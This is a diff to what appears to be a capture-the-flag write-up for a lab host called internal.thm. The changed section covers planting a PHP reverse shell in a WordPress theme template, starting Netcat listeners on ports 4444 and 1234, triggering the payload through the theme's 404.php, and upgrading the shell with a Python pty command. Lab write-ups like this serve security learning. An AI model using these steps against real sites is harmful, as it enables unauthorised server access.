@@ -104,9 +104,18 @@ After Admin page Login
 3. Replaced the template contents with a PHP reverse shell pointing to the attacker IP on port `4444`.
 4. Started a Netcat listener (`nc -lvnp 4444`) and triggered the payload by visiting `http://internal.thm`.
 
-![WordPress Reverse Shell](PoC/02-wp-reverse-shell.png)
+Start Netcate
 
-Shell access was obtained as `www-data`, and the shell was stabilized using Python:
+```bash
+nc -lvnp 1234
+```
+Visite URL
+
+```bash
+http://internal.thm/blog/wp-content/themes/twentyseventeen/404.php
+```
+
+After getting Shell access was obtained as `www-data`, and the shell was stabilized using Python:
 
 ```bash
 python3 -c 'import pty; pty.spawn("/bin/bash")'
